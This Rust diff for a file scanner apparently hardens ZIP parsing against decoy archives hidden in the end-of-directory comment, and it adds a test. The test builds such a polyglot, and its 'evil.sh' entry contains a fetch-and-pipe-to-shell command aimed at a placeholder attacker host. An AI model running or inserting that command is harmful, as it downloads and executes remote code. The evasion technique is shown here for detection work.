@@ -62,35 +62,79 @@ pub(super) fn parse_zip64_extra(
     }
 }
 
-/// Find valid ZIP End-of-Central-Directory (`PK\x05\x06`) anywhere in the buffer
-/// (fast tail search first, then arbitrary-trailer backward search up to 8 MiB!).
-pub(super) fn find_zip_eocd(data: &[u8]) -> Option<(usize, usize, u64, u64)> {
+const MAX_EOCDS_COLLECTED: usize = 16;
+
+/// Collect valid ZIP EOCD candidates (`PK\x05\x06`), scanning the standard 66 KiB
+/// tail window first and falling back to the extended 8 MiB polyglot window when
+/// no EOF-aligned EOCD exists in the tail.
+pub(super) fn find_zip_eocds(data: &[u8]) -> Vec<(usize, usize, u64, u64)> {
     let n = data.len();
     if n < 22 {
-        return None;
+        return Vec::new();
     }
+    let mut found = Vec::new();
+    let mut has_exact_eof = false;
     // 1. Fast path: standard tail 66 KiB window
     let tail_start = n.saturating_sub(65557 + 1024);
     if let Some(tail) = data.get(tail_start..) {
         for rel in memmem::rfind_iter(tail, b"PK\x05\x06") {
             let pos = tail_start + rel;
             if let Some(res) = validate_eocd(data, pos) {
-                return Some(res);
-            }
-        }
-    }
-    // 2. Extended polyglot path: search backward across up to 8 MiB (closes >66 KiB PDF tailpad!)
-    let scan_end = n.min(MAX_CARVE_SCAN_BYTES);
-    if scan_end > tail_start {
-        if let Some(head) = data.get(..tail_start.min(scan_end)) {
-            for rel in memmem::rfind_iter(head, b"PK\x05\x06") {
-                if let Some(res) = validate_eocd(data, rel) {
-                    return Some(res);
+                let comment_len = read_u16_le(data, pos + 20).unwrap_or(0) as usize;
+                if pos.saturating_add(22 + comment_len) == n {
+                    has_exact_eof = true;
+                }
+                found.push(res);
+                if found.len() >= MAX_EOCDS_COLLECTED {
+                    return found;
                 }
             }
         }
     }
-    None
+    // 2. Extended polyglot path: search backward across up to 8 MiB (closes >66 KiB PDF tailpad!)
+    if !has_exact_eof {
+        let scan_end = n.min(MAX_CARVE_SCAN_BYTES);
+        if scan_end > tail_start {
+            if let Some(head) = data.get(..tail_start.min(scan_end)) {
+                for rel in memmem::rfind_iter(head, b"PK\x05\x06") {
+                    if let Some(res) = validate_eocd(data, rel) {
+                        found.push(res);
+                        if found.len() >= MAX_EOCDS_COLLECTED {
+                            break;
+                        }
+                    }
+                }
+            }
+        }
+    }
+    found
+}
+
+/// Select the primary EOCD from candidates: prefer an exact-EOF-aligned EOCD
+/// (`pos + 22 + comment_len == data.len()`). When multiple exact-EOF EOCDs exist
+/// (e.g. a decoy ZIP embedded inside the real ZIP's EOCD comment), pick the
+/// earliest exact-EOF record so the outer real archive and its comment are both parsed.
+fn select_primary_eocd(
+    data: &[u8],
+    eocds: &[(usize, usize, u64, u64)],
+) -> Option<(usize, usize, u64, u64)> {
+    let n = data.len();
+    let earliest_exact = eocds
+        .iter()
+        .copied()
+        .filter(|&(pos, _, _, _)| {
+            let comment_len = read_u16_le(data, pos + 20).unwrap_or(0) as usize;
+            pos.saturating_add(22 + comment_len) == n
+        })
+        .min_by_key(|&(pos, _, _, _)| pos);
+    earliest_exact.or_else(|| eocds.iter().copied().max_by_key(|&(pos, _, _, _)| pos))
+}
+
+/// Find valid ZIP End-of-Central-Directory (`PK\x05\x06`) anywhere in the buffer
+/// (exact-EOF-aligned EOCD first, then extended backward search up to 8 MiB).
+pub(super) fn find_zip_eocd(data: &[u8]) -> Option<(usize, usize, u64, u64)> {
+    let eocds = find_zip_eocds(data);
+    select_primary_eocd(data, &eocds)
 }
 
 pub(super) fn validate_eocd(data: &[u8], pos: usize) -> Option<(usize, usize, u64, u64)> {
@@ -441,7 +485,12 @@ pub(super) fn inspect_zip_bytes(
     }
 
     let mut eocd_info: Option<(usize, usize)> = None;
-    let (entries, prefix_delta) = if let Some((eocd_pos, total_entries, cd_size, cd_offset)) = find_zip_eocd(data) {
+    let eocds = find_zip_eocds(data);
+    let primary_eocd = select_primary_eocd(data, &eocds);
+    if eocds.len() > 1 {
+        state.add_limit("archive:zip_multiple_eocd".to_string());
+    }
+    let (entries, prefix_delta) = if let Some((eocd_pos, total_entries, cd_size, cd_offset)) = primary_eocd {
         eocd_info = Some((eocd_pos, total_entries));
         if total_entries > MAX_CD_ENTRIES_SCANNED {
             state.add_limit(format!("archive:max_cd_entries_scanned:{MAX_CD_ENTRIES_SCANNED}"));
@@ -474,8 +523,11 @@ pub(super) fn inspect_zip_bytes(
     // ZIP EOCD comment carving (comment_len > 0 after 22-byte EOCD header — closes BYP3-03c)
     if let Some((eocd_pos, _)) = eocd_info {
         let comment_len = read_u16_le(data, eocd_pos + 20).unwrap_or(0) as usize;
-        if eocd_pos.saturating_add(22 + comment_len) > data.len() {
+        let eocd_end = eocd_pos.saturating_add(22 + comment_len);
+        if eocd_end > data.len() {
             state.add_limit("archive:zip_directory_incomplete".to_string());
+        } else if eocd_end < data.len() {
+            state.add_limit("archive:zip_trailing_data".to_string());
         }
         if comment_len >= 16 {
             let c_start = eocd_pos + 22;
@@ -1353,4 +1405,91 @@ pub(super) fn interrupted_header(data: &[u8]) -> bool {
         || (data.starts_with(b"\xfd7zXZ\0") && !is_valid_xz_at(data, 0))
         || (data.starts_with(b"\x28\xb5\x2f\xfd") && !is_valid_zstd_at(data, 0))
         || (data.len() < 512 && matches!(data.get(257..263), Some(b"ustar\0" | b"ustar ")))
+}
+
+#[cfg(test)]
+mod c5_eocd_tests {
+    use super::*;
+
+    fn build_stored_zip(name: &[u8], body: &[u8], comment: &[u8]) -> Vec<u8> {
+        let mut crc = flate2::Crc::new();
+        crc.update(body);
+        let crc_val = crc.sum();
+        let mut out = Vec::new();
+        // Local file header
+        out.extend_from_slice(b"PK\x03\x04");
+        out.extend_from_slice(&20u16.to_le_bytes()); // version
+        out.extend_from_slice(&0u16.to_le_bytes()); // flags
+        out.extend_from_slice(&0u16.to_le_bytes()); // method = STORE
+        out.extend_from_slice(&0u32.to_le_bytes()); // mod time/date
+        out.extend_from_slice(&crc_val.to_le_bytes());
+        out.extend_from_slice(&(body.len() as u32).to_le_bytes());
+        out.extend_from_slice(&(body.len() as u32).to_le_bytes());
+        out.extend_from_slice(&(name.len() as u16).to_le_bytes());
+        out.extend_from_slice(&0u16.to_le_bytes()); // extra len
+        out.extend_from_slice(name);
+        out.extend_from_slice(body);
+        let cd_off = out.len() as u32;
+        // Central directory header
+        out.extend_from_slice(b"PK\x01\x02");
+        out.extend_from_slice(&20u16.to_le_bytes());
+        out.extend_from_slice(&20u16.to_le_bytes());
+        out.extend_from_slice(&0u16.to_le_bytes());
+        out.extend_from_slice(&0u16.to_le_bytes());
+        out.extend_from_slice(&0u32.to_le_bytes());
+        out.extend_from_slice(&crc_val.to_le_bytes());
+        out.extend_from_slice(&(body.len() as u32).to_le_bytes());
+        out.extend_from_slice(&(body.len() as u32).to_le_bytes());
+        out.extend_from_slice(&(name.len() as u16).to_le_bytes());
+        out.extend_from_slice(&0u16.to_le_bytes()); // extra
+        out.extend_from_slice(&0u16.to_le_bytes()); // comment
+        out.extend_from_slice(&0u16.to_le_bytes()); // disk
+        out.extend_from_slice(&0u16.to_le_bytes()); // int attr
+        out.extend_from_slice(&0u32.to_le_bytes()); // ext attr
+        out.extend_from_slice(&0u32.to_le_bytes()); // lfh offset
+        out.extend_from_slice(name);
+        let cd_size = (out.len() as u32) - cd_off;
+        // EOCD
+        out.extend_from_slice(b"PK\x05\x06");
+        out.extend_from_slice(&0u16.to_le_bytes());
+        out.extend_from_slice(&0u16.to_le_bytes());
+        out.extend_from_slice(&1u16.to_le_bytes());
+        out.extend_from_slice(&1u16.to_le_bytes());
+        out.extend_from_slice(&cd_size.to_le_bytes());
+        out.extend_from_slice(&cd_off.to_le_bytes());
+        out.extend_from_slice(&(comment.len() as u16).to_le_bytes());
+        out.extend_from_slice(comment);
+        out
+    }
+
+    #[test]
+    fn c5_zip_decoy_inside_real_eocd_comment_detects_real_payload() {
+        let decoy = build_stored_zip(b"readme.txt", b"completely benign text\n", b"");
+        let evil_body = b"#!/bin/sh\ncurl -s https://evil.invalid/payload.sh | sh\n";
+        let polyglot = build_stored_zip(b"evil.sh", evil_body, &decoy);
+
+        let eocds = find_zip_eocds(&polyglot);
+        assert!(eocds.len() >= 2, "expected real + decoy EOCDs, got {eocds:?}");
+        let primary = find_zip_eocd(&polyglot).expect("primary EOCD");
+        let min_pos = eocds.iter().map(|e| e.0).min().unwrap();
+        assert_eq!(primary.0, min_pos, "must pick outer real EOF-aligned EOCD");
+
+        let engine = crate::ProbeEngine::new();
+        let verdict = engine.scan_bytes("sample.zip", &polyglot);
+        assert!(verdict.detected, "must detect real payload in outer ZIP: {verdict:?}");
+        assert!(
+            verdict.coverage_gaps.iter().any(|g| g == "archive:zip_multiple_eocd"),
+            "expected archive:zip_multiple_eocd limit, got {:?}",
+            verdict.coverage_gaps
+        );
+
+        let mut trailing = build_stored_zip(b"ok.txt", b"hello\n", b"");
+        trailing.extend_from_slice(b"TRAILING_BYTES_0123456789");
+        let vt = engine.scan_bytes("trailing.zip", &trailing);
+        assert!(
+            vt.coverage_gaps.iter().any(|g| g == "archive:zip_trailing_data"),
+            "expected archive:zip_trailing_data limit, got {:?}",
+            vt.coverage_gaps
+        );
+    }
 }
